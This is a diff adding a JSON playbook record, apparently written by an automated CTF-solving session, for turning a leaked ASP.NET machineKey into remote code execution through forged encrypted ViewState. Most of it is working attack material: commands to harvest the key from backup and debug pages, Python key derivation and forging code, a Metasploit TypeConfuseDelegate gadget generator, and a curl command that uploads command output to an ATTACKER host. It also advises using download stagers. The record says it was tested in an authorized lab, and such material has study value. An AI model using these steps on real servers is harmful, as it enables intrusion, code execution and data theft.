@@ -1,0 +1,558 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "The machineKey disclosure response or configuration excerpt",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "A live ViewState sample and its generator value",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Proof the derived keys decrypt and HMAC-validate the sample",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "A callback or file artifact proving the gadget executed as the app-pool identity",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Derived keys decrypt the live ViewState to the ff01 preamble and the HMAC matches",
+      "The forged ViewState produces a gadget-shaped exception rather than a MAC error",
+      "The target reaches the callback endpoint or uploads command output"
+    ],
+    "artifacts": [
+      "decrypted ViewState sample",
+      "forged payload",
+      "callback request/body",
+      "command output"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Using the raw machineKey as the AES/HMAC key instead of the SP800-108 purpose-derived keys",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "Wrong TemplateSourceDirectory/Type purposes for the page path",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "Including the generator in the MAC when the ViewState is encrypted",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "Choosing a WPF gadget on a host without PresentationFramework",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "Assuming HTTP 500 means failure; the gadget may have run asynchronously",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 20,
+    "max_minutes": 90,
+    "notes": "Most time is spent deriving the .NET 4.5 purposes and validating the live ViewState MAC."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "web-aspnet-viewstate-machinekey-rce",
+  "technique_id": "TECH-EE913FFBAE105DB9",
+  "name": "ASP.NET 4.5 encrypted ViewState RCE with a leaked machineKey (SP800-108 purpose keys)",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "deserialization",
+  "platform": "Windows IIS / ASP.NET MVC with legacy WebForms page; .NET Framework 4.5+ ViewState protection",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "IIS",
+    "ASP.NET WebForms",
+    ".NET Framework 4.5+",
+    "ViewState",
+    "LosFormatter",
+    "BinaryFormatter"
+  ],
+  "description": "When an ASP.NET application uses a static machineKey (validationKey/decryptionKey in web.config or leaked through a debug error page), an attacker can forge the __VIEWSTATE payload. On .NET Framework 4.5+ the runtime does not use the raw machineKey: it derives purpose-scoped encryption and signing keys with SP800-108 (HMAC-SHA512), where the purposes are the page's TemplateSourceDirectory and Type. Once those keys are derived, wrap any LosFormatter gadget in IV + AES-CBC(PKCS7) + HMAC-SHA1 over IV||ciphertext, then POST it as __VIEWSTATE. TypeConfuseDelegate is a pure-mscorlib gadget that executes cmd /c during SortedSet deserialization.",
+  "concept": "Turn a disclosed ASP.NET machineKey into remote command execution through encrypted, MAC-validated ViewState deserialization.",
+  "objective": "Turn a disclosed ASP.NET machineKey into remote command execution through encrypted, MAC-validated ViewState deserialization.",
+  "prerequisites": [
+    "A reachable ASP.NET page with __VIEWSTATE and __VIEWSTATEGENERATOR",
+    "Static machineKey (validationKey/decryptionKey) disclosed",
+    "Target-reachable callback listener or another exfil channel"
+  ],
+  "indicators": [
+    "IIS/ASP.NET app exposes a legacy .aspx page with __VIEWSTATE and __VIEWSTATEGENERATOR",
+    "__VIEWSTATE base64 does not start with the cleartext LosFormatter token ff 01 (it is encrypted)",
+    "A backup or debug error page discloses validationKey, decryptionKey and validation algorithm",
+    "Requesting a missing/invalid parameter with ?debug=true returns a 500 containing the machineKey",
+    "The leaked decryptionKey is 48 hex chars (AES-192) or 64 hex chars (AES-256)"
+  ],
+  "flag_method": {
+    "method": "Execute a file-read command through the deserialization gadget and POST the file contents to an attacker-controlled HTTP endpoint.",
+    "location": "Common locations: C:\\Users\\Public\\user.txt, C:\\Users\\<user>\\Desktop\\user.txt, C:\\Users\\Administrator\\Desktop\\root.txt, web root, C:\\Windows\\Temp.",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "On .NET 4.5+ the raw machineKey is not the AES/HMAC key; SP800-108 purposes (TemplateSourceDirectory + Type) must match the page path exactly.",
+    "For encrypted ViewState the HMAC covers only IV||ciphertext; __VIEWSTATEGENERATOR is only part of the MAC for unencrypted ViewState.",
+    "TypeConfuseDelegate is more reliable than TextFormattingRunProperties: it needs only mscorlib and executes during SortedSet deserialization, while WPF gadgets may throw a cast exception after (or before) running.",
+    "The HTTP response returns 500 even on success; confirm execution with an outbound callback, not the status code.",
+    "Avoid regenerating the gadget per command: embed a small cmd/PowerShell stager that downloads a script from the attacker, then iterate freely.",
+    "Use a managed callback listener (ctf-hunter listener_start/stager_* or /opt/ctf-toolkit) instead of ad-hoc servers; confirm target-to-attacker egress with a one-line curl gadget before debugging the payload.",
+    "Windows .bat files fetched from Linux must use CRLF line endings, or cmd.exe may stop executing after an early line.",
+    "The /opt/ctf-toolkit viewstate command implements decrypt/validate/forge with the exact SP800-108 purposes; use `viewstate decrypt --force` only when debugging."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-11-29"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated end-to-end in an authorized challenge lab: derived keys decrypted and MAC-verified against the live ViewState, then a TypeConfuseDelegate payload executed as the IIS app-pool domain user. No live flags or keys are stored here.",
+    "evidence": "Live ViewState decrypted to ff01 with a matching HMAC-SHA1; POST returned the expected gadget cast error and the target fetched the stager over HTTP; whoami output identified the app-pool identity.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-11-30T04:12:09.432902+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated end-to-end in an authorized challenge lab: derived keys decrypted and MAC-verified against the live ViewState, then a TypeConfuseDelegate payload executed as the IIS app-pool domain user. No live flags or keys are stored here. Live ViewState decrypted to ff01 with a matching HMAC-SHA1; POST returned the expected gadget cast error and the target fetched the stager over HTTP; whoami output identified the app-pool identity.",
+  "when": {
+    "signals": [
+      "Encrypted __VIEWSTATE with MAC validation and a disclosed machineKey",
+      "Known __VIEWSTATEGENERATOR (e.g. 0CA456E0) and page path such as /legacy/RequestStatus.aspx",
+      "ysoserial.net unavailable or unable to run on Linux",
+      "Need RCE as the IIS app-pool identity without a webshell upload"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": "Windows",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "confirm-encrypted-viewstate",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the ViewState is encrypted and MAC-protected",
+      "action": "Fetch the page, extract __VIEWSTATE and __VIEWSTATEGENERATOR, and base64-decode the ViewState. Cleartext LosFormatter starts with ff 01; encrypted ViewState does not. The generator identifies the page path/app path combination used for the purpose strings.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://TARGET/legacy/RequestStatus.aspx?id=1' -o page.html; grep -o 'name=\"__VIEWSTATE\"[^>]*value=\"[^\"]*\"' page.html; grep -o 'name=\"__VIEWSTATEGENERATOR\"[^>]*value=\"[^\"]*\"' page.html; python3 -c \"import base64,re;d=base64.b64decode(re.search(r'__VIEWSTATE[^>]*value=\\\"([^\\\"]+)',open('page.html').read()).group(1));print(len(d),d[:8].hex())\"",
+      "commands": [
+        {
+          "shell": "curl -s 'http://TARGET/legacy/RequestStatus.aspx?id=1' -o page.html; grep -o 'name=\"__VIEWSTATE\"[^>]*value=\"[^\"]*\"' page.html; grep -o 'name=\"__VIEWSTATEGENERATOR\"[^>]*value=\"[^\"]*\"' page.html; python3 -c \"import base64,re;d=base64.b64decode(re.search(r'__VIEWSTATE[^>]*value=\\\"([^\\\"]+)',open('page.html').read()).group(1));print(len(d),d[:8].hex())\"",
+          "description": "",
+          "expected": "ViewState decodes to binary that does not begin ff01; the generator is a stable 8-hex-digit value."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "ViewState decodes to binary that does not begin ff01; the generator is a stable 8-hex-digit value.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If it begins ff01, MAC may be disabled: use ysoserial.net -f LosFormatter directly and skip the AES/HMAC wrapping.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "leak-machinekey",
+      "order": 2,
+      "phase": "recon",
+      "title": "Leak the machineKey from the backup source or debug error",
+      "action": "Look for backup/source files (global.asax.bak, web.config.bak) and trigger the application error handler with ?debug=true on a legacy path. The error page may print validationKey, decryptionKey and validation algorithm.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://TARGET/global.asax.bak'; curl -s 'http://TARGET/legacy/RequestStatus.aspx?debug=true' | grep -iE 'validationKey|decryptionKey|validation='",
+      "commands": [
+        {
+          "shell": "curl -s 'http://TARGET/global.asax.bak'; curl -s 'http://TARGET/legacy/RequestStatus.aspx?debug=true' | grep -iE 'validationKey|decryptionKey|validation='",
+          "description": "",
+          "expected": "validationKey=<HEX>, decryptionKey=<HEX>, validation=SHA1|SHA256|... appear in the response."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "validationKey=<HEX>, decryptionKey=<HEX>, validation=SHA1|SHA256|... appear in the response.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate other backups, web.config, App_Data, or IIS short-name disclosures; the machineKey must be static (not AutoGenerate).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "derive-purpose-keys",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Derive the .NET 4.5 purpose keys from the machineKey",
+      "action": "Build the purpose strings from the page path and app path, then run SP800-108 counter-mode KDF with HMAC-SHA512. Primary purpose is WebForms.HiddenFieldPageStatePersister.ClientState; specific purposes are 'TemplateSourceDirectory: /DIR' and 'Type: DIR_PAGE_ASPX' (uppercase). Derive an encryption key from decryptionKey and a validation key from validationKey, each at the master key length.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import hmac, hashlib, struct\n\ndef vlq(s):\n    b = s.encode(); out = bytearray(); n = len(b)\n    while n >= 0x80:\n        out.append((n | 0x80) & 0xff); n >>= 7\n    out.append(n); return bytes(out) + b\n\ndef derive(master_hex, purposes, bits):\n    label = b'WebForms.HiddenFieldPageStatePersister.ClientState'\n    ctx = b''.join(vlq(p) for p in purposes)\n    buf = struct.pack('>I', 1) + label + b'\\x00' + ctx + struct.pack('>I', bits)\n    return hmac.new(bytes.fromhex(master_hex), buf, hashlib.sha512).digest()[:bits // 8]\n\npurposes = ['TemplateSourceDirectory: /LEGACY', 'Type: LEGACY_REQUESTSTATUS_ASPX']\ndk = bytes.fromhex('DECRYPTION_KEY_HEX')\nvk = bytes.fromhex('VALIDATION_KEY_HEX')\nek = derive('DECRYPTION_KEY_HEX', purposes, len(dk) * 8)\nvkey = derive('VALIDATION_KEY_HEX', purposes, len(vk) * 8)\nprint(ek.hex(), vkey.hex())",
+      "language": "python",
+      "tool": "",
+      "expected": "Derived keys are deterministic; decrypting the live ViewState yields plaintext beginning ff01 and its trailing 20-byte HMAC-SHA1 validates over IV||ciphertext.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Verify purposes against __VIEWSTATEGENERATOR using badsecrets Viewstate_Helpers(url, generator).get_all_specific_purposes(); try apppath variants ('/' vs '/legacy') and the alternate uppercase forms.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "validate-crypto",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Validate the derived keys against the live ViewState",
+      "action": "Split the live ViewState into IV (16 bytes), ciphertext, and trailing HMAC (20 bytes for SHA1). Decrypt with AES-CBC and check the ff01 preamble; recompute HMAC-SHA1 over IV||ciphertext with the derived validation key.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import hmac, hashlib\nfrom Crypto.Cipher import AES\niv, ct, mac = data[:16], data[16:-20], data[-20:]\npt = AES.new(ek, AES.MODE_CBC, iv).decrypt(ct)\nassert pt[:2] == b'\\xff\\x01' and hmac.compare_digest(hmac.new(vkey, iv + ct, hashlib.sha1).digest(), mac)",
+      "language": "python",
+      "tool": "",
+      "expected": "Preamble ff01 and HMAC match. This proves the purposes and algorithms before sending an exploit payload.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the HMAC matches but the preamble does not, the encryption purposes differ from the validation purposes; check the .NET version and whether the page sets ViewStateUserKey.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "generate-gadget",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Generate a LosFormatter TypeConfuseDelegate gadget",
+      "action": "Use Metasploit's pure-Ruby .NET serializer with TypeConfuseDelegate (mscorlib only, no WPF dependency). The generator prepends 'cmd /c' to the command. Alternatively use ysoserial.net -g TypeConfuseDelegate -f LosFormatter.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "require 'nokogiri'; require 'base64'\nrequire 'msf/util/dot_net_deserialization'\nrequire 'msf/util/dot_net_deserialization/assemblies'\nrequire 'msf/util/dot_net_deserialization/enums'\nrequire 'msf/util/dot_net_deserialization/types'\nrequire 'msf/util/dot_net_deserialization/formatters'\nDir.glob('/opt/metasploit-framework/embedded/framework/lib/msf/util/dot_net_deserialization/formatters/*.rb').sort.each { |f| require f }\nrequire 'msf/util/dot_net_deserialization/gadget_chains'\nDir.glob('/opt/metasploit-framework/embedded/framework/lib/msf/util/dot_net_deserialization/gadget_chains/*.rb').sort.each { |f| require f }\nd = Msf::Util::DotNetDeserialization.generate('curl http://ATTACKER/ping', gadget_chain: :TypeConfuseDelegate, formatter: :LosFormatter)\nFile.binwrite('/tmp/gadget.bin', d)",
+      "language": "ruby",
+      "tool": "",
+      "expected": "gadget.bin begins ff 01 and contains the command string; type names reference mscorlib only.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If Metasploit's constants fail to load, run the script through msfconsole's ruby command, or use ysoserial.exe with mono/wine.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "wrap-and-post",
+      "order": 6,
+      "phase": "exploitation",
+      "title": "Encrypt, sign and POST the forged ViewState",
+      "action": "PKCS7-pad the gadget, generate a random 16-byte IV, encrypt with the derived key, and HMAC-SHA1 over IV||ciphertext. Base64 the blob and POST it with the original __VIEWSTATEGENERATOR. When the ViewState is encrypted, the generator is not part of the MAC.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import os, base64, hmac, hashlib, requests\nfrom Crypto.Cipher import AES\nfrom Crypto.Util.Padding import pad\npt = open('/tmp/gadget.bin','rb').read()\niv = os.urandom(16)\nct = AES.new(ek, AES.MODE_CBC, iv).encrypt(pad(pt, 16))\nvs = base64.b64encode(iv + ct + hmac.new(vkey, iv + ct, hashlib.sha1).digest()).decode()\nr = requests.post('http://TARGET/legacy/RequestStatus.aspx?debug=true&id=2',\n                  data={'__VIEWSTATE': vs, '__VIEWSTATEGENERATOR': 'GENERATOR_HEX'}, timeout=30)\nprint(r.status_code)",
+      "language": "python",
+      "tool": "",
+      "expected": "HTTP 500 whose error page shows the gadget's exception (e.g. SortedSet cannot cast to Pair) rather than a MAC/viewstate corruption error. The command runs asynchronously.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "A 'MAC validation failed' error means the derived keys/purposes are wrong; a 200 means the payload was accepted but the page did not deserialize the object as expected.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exfil-output",
+      "order": 7,
+      "phase": "post_exploitation",
+      "title": "Exfiltrate command output with built-in curl",
+      "action": "IIS app-pool identities usually cannot open a reverse shell. Use Windows' built-in curl.exe to upload command output to an attacker HTTP server; the command is executed by cmd /c so & chains and redirection work.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "GADGET_CMD='(whoami & hostname & dir /s /b C:\\Users\\*flag.txt) > C:\\Windows\\Temp\\r.txt 2>&1 & curl --data-binary @C:\\Windows\\Temp\\r.txt http://ATTACKER:8081/up/r'",
+      "commands": [
+        {
+          "shell": "GADGET_CMD='(whoami & hostname & dir /s /b C:\\Users\\*flag.txt) > C:\\Windows\\Temp\\r.txt 2>&1 & curl --data-binary @C:\\Windows\\Temp\\r.txt http://ATTACKER:8081/up/r'",
+          "description": "",
+          "expected": "The attacker's HTTP server receives a POST containing the command output."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The attacker's HTTP server receives a POST containing the command output.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If curl.exe is unavailable, use certutil -urlcache for downloads or PowerShell Invoke-WebRequest; verify a simple callback before chaining complex commands.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "confirm-encrypted-viewstate",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the ViewState is encrypted and MAC-protected",
+      "action": "Fetch the page, extract __VIEWSTATE and __VIEWSTATEGENERATOR, and base64-decode the ViewState. Cleartext LosFormatter starts with ff 01; encrypted ViewState does not. The generator identifies the page path/app path combination used for the purpose strings.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://TARGET/legacy/RequestStatus.aspx?id=1' -o page.html; grep -o 'name=\"__VIEWSTATE\"[^>]*value=\"[^\"]*\"' page.html; grep -o 'name=\"__VIEWSTATEGENERATOR\"[^>]*value=\"[^\"]*\"' page.html; python3 -c \"import base64,re;d=base64.b64decode(re.search(r'__VIEWSTATE[^>]*value=\\\"([^\\\"]+)',open('page.html').read()).group(1));print(len(d),d[:8].hex())\"",
+      "commands": [
+        {
+          "shell": "curl -s 'http://TARGET/legacy/RequestStatus.aspx?id=1' -o page.html; grep -o 'name=\"__VIEWSTATE\"[^>]*value=\"[^\"]*\"' page.html; grep -o 'name=\"__VIEWSTATEGENERATOR\"[^>]*value=\"[^\"]*\"' page.html; python3 -c \"import base64,re;d=base64.b64decode(re.search(r'__VIEWSTATE[^>]*value=\\\"([^\\\"]+)',open('page.html').read()).group(1));print(len(d),d[:8].hex())\"",
+          "description": "",
+          "expected": "ViewState decodes to binary that does not begin ff01; the generator is a stable 8-hex-digit value."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "ViewState decodes to binary that does not begin ff01; the generator is a stable 8-hex-digit value.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If it begins ff01, MAC may be disabled: use ysoserial.net -f LosFormatter directly and skip the AES/HMAC wrapping.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "leak-machinekey",
+      "order": 2,
+      "phase": "recon",
+      "title": "Leak the machineKey from the backup source or debug error",
+      "action": "Look for backup/source files (global.asax.bak, web.config.bak) and trigger the application error handler with ?debug=true on a legacy path. The error page may print validationKey, decryptionKey and validation algorithm.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://TARGET/global.asax.bak'; curl -s 'http://TARGET/legacy/RequestStatus.aspx?debug=true' | grep -iE 'validationKey|decryptionKey|validation='",
+      "commands": [
+        {
+          "shell": "curl -s 'http://TARGET/global.asax.bak'; curl -s 'http://TARGET/legacy/RequestStatus.aspx?debug=true' | grep -iE 'validationKey|decryptionKey|validation='",
+          "description": "",
+          "expected": "validationKey=<HEX>, decryptionKey=<HEX>, validation=SHA1|SHA256|... appear in the response."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "validationKey=<HEX>, decryptionKey=<HEX>, validation=SHA1|SHA256|... appear in the response.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate other backups, web.config, App_Data, or IIS short-name disclosures; the machineKey must be static (not AutoGenerate).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "derive-purpose-keys",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Derive the .NET 4.5 purpose keys from the machineKey",
+      "action": "Build the purpose strings from the page path and app path, then run SP800-108 counter-mode KDF with HMAC-SHA512. Primary purpose is WebForms.HiddenFieldPageStatePersister.ClientState; specific purposes are 'TemplateSourceDirectory: /DIR' and 'Type: DIR_PAGE_ASPX' (uppercase). Derive an encryption key from decryptionKey and a validation key from validationKey, each at the master key length.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import hmac, hashlib, struct\n\ndef vlq(s):\n    b = s.encode(); out = bytearray(); n = len(b)\n    while n >= 0x80:\n        out.append((n | 0x80) & 0xff); n >>= 7\n    out.append(n); return bytes(out) + b\n\ndef derive(master_hex, purposes, bits):\n    label = b'WebForms.HiddenFieldPageStatePersister.ClientState'\n    ctx = b''.join(vlq(p) for p in purposes)\n    buf = struct.pack('>I', 1) + label + b'\\x00' + ctx + struct.pack('>I', bits)\n    return hmac.new(bytes.fromhex(master_hex), buf, hashlib.sha512).digest()[:bits // 8]\n\npurposes = ['TemplateSourceDirectory: /LEGACY', 'Type: LEGACY_REQUESTSTATUS_ASPX']\ndk = bytes.fromhex('DECRYPTION_KEY_HEX')\nvk = bytes.fromhex('VALIDATION_KEY_HEX')\nek = derive('DECRYPTION_KEY_HEX', purposes, len(dk) * 8)\nvkey = derive('VALIDATION_KEY_HEX', purposes, len(vk) * 8)\nprint(ek.hex(), vkey.hex())",
+      "language": "python",
+      "tool": "",
+      "expected": "Derived keys are deterministic; decrypting the live ViewState yields plaintext beginning ff01 and its trailing 20-byte HMAC-SHA1 validates over IV||ciphertext.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Verify purposes against __VIEWSTATEGENERATOR using badsecrets Viewstate_Helpers(url, generator).get_all_specific_purposes(); try apppath variants ('/' vs '/legacy') and the alternate uppercase forms.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "validate-crypto",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Validate the derived keys against the live ViewState",
+      "action": "Split the live ViewState into IV (16 bytes), ciphertext, and trailing HMAC (20 bytes for SHA1). Decrypt with AES-CBC and check the ff01 preamble; recompute HMAC-SHA1 over IV||ciphertext with the derived validation key.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import hmac, hashlib\nfrom Crypto.Cipher import AES\niv, ct, mac = data[:16], data[16:-20], data[-20:]\npt = AES.new(ek, AES.MODE_CBC, iv).decrypt(ct)\nassert pt[:2] == b'\\xff\\x01' and hmac.compare_digest(hmac.new(vkey, iv + ct, hashlib.sha1).digest(), mac)",
+      "language": "python",
+      "tool": "",
+      "expected": "Preamble ff01 and HMAC match. This proves the purposes and algorithms before sending an exploit payload.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the HMAC matches but the preamble does not, the encryption purposes differ from the validation purposes; check the .NET version and whether the page sets ViewStateUserKey.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "generate-gadget",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Generate a LosFormatter TypeConfuseDelegate gadget",
+      "action": "Use Metasploit's pure-Ruby .NET serializer with TypeConfuseDelegate (mscorlib only, no WPF dependency). The generator prepends 'cmd /c' to the command. Alternatively use ysoserial.net -g TypeConfuseDelegate -f LosFormatter.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "require 'nokogiri'; require 'base64'\nrequire 'msf/util/dot_net_deserialization'\nrequire 'msf/util/dot_net_deserialization/assemblies'\nrequire 'msf/util/dot_net_deserialization/enums'\nrequire 'msf/util/dot_net_deserialization/types'\nrequire 'msf/util/dot_net_deserialization/formatters'\nDir.glob('/opt/metasploit-framework/embedded/framework/lib/msf/util/dot_net_deserialization/formatters/*.rb').sort.each { |f| require f }\nrequire 'msf/util/dot_net_deserialization/gadget_chains'\nDir.glob('/opt/metasploit-framework/embedded/framework/lib/msf/util/dot_net_deserialization/gadget_chains/*.rb').sort.each { |f| require f }\nd = Msf::Util::DotNetDeserialization.generate('curl http://ATTACKER/ping', gadget_chain: :TypeConfuseDelegate, formatter: :LosFormatter)\nFile.binwrite('/tmp/gadget.bin', d)",
+      "language": "ruby",
+      "tool": "",
+      "expected": "gadget.bin begins ff 01 and contains the command string; type names reference mscorlib only.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If Metasploit's constants fail to load, run the script through msfconsole's ruby command, or use ysoserial.exe with mono/wine.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "wrap-and-post",
+      "order": 6,
+      "phase": "exploitation",
+      "title": "Encrypt, sign and POST the forged ViewState",
+      "action": "PKCS7-pad the gadget, generate a random 16-byte IV, encrypt with the derived key, and HMAC-SHA1 over IV||ciphertext. Base64 the blob and POST it with the original __VIEWSTATEGENERATOR. When the ViewState is encrypted, the generator is not part of the MAC.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import os, base64, hmac, hashlib, requests\nfrom Crypto.Cipher import AES\nfrom Crypto.Util.Padding import pad\npt = open('/tmp/gadget.bin','rb').read()\niv = os.urandom(16)\nct = AES.new(ek, AES.MODE_CBC, iv).encrypt(pad(pt, 16))\nvs = base64.b64encode(iv + ct + hmac.new(vkey, iv + ct, hashlib.sha1).digest()).decode()\nr = requests.post('http://TARGET/legacy/RequestStatus.aspx?debug=true&id=2',\n                  data={'__VIEWSTATE': vs, '__VIEWSTATEGENERATOR': 'GENERATOR_HEX'}, timeout=30)\nprint(r.status_code)",
+      "language": "python",
+      "tool": "",
+      "expected": "HTTP 500 whose error page shows the gadget's exception (e.g. SortedSet cannot cast to Pair) rather than a MAC/viewstate corruption error. The command runs asynchronously.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "A 'MAC validation failed' error means the derived keys/purposes are wrong; a 200 means the payload was accepted but the page did not deserialize the object as expected.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exfil-output",
+      "order": 7,
+      "phase": "post_exploitation",
+      "title": "Exfiltrate command output with built-in curl",
+      "action": "IIS app-pool identities usually cannot open a reverse shell. Use Windows' built-in curl.exe to upload command output to an attacker HTTP server; the command is executed by cmd /c so & chains and redirection work.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "GADGET_CMD='(whoami & hostname & dir /s /b C:\\Users\\*flag.txt) > C:\\Windows\\Temp\\r.txt 2>&1 & curl --data-binary @C:\\Windows\\Temp\\r.txt http://ATTACKER:8081/up/r'",
+      "commands": [
+        {
+          "shell": "GADGET_CMD='(whoami & hostname & dir /s /b C:\\Users\\*flag.txt) > C:\\Windows\\Temp\\r.txt 2>&1 & curl --data-binary @C:\\Windows\\Temp\\r.txt http://ATTACKER:8081/up/r'",
+          "description": "",
+          "expected": "The attacker's HTTP server receives a POST containing the command output."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The attacker's HTTP server receives a POST containing the command output.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If curl.exe is unavailable, use certutil -urlcache for downloads or PowerShell Invoke-WebRequest; verify a simple callback before chaining complex commands.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "viewstate",
+    "ysoserial.net",
+    "ds-gadget",
+    "metasploit dot_net_deserialization",
+    "python3",
+    "curl",
+    "ctf-exec"
+  ],
+  "playbook_type": "technique",
+  "success_count": 3,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-30T04:12:09.437033+00:00",
+  "updated_at": "2026-11-30T04:35:07.209292+00:00"
+}
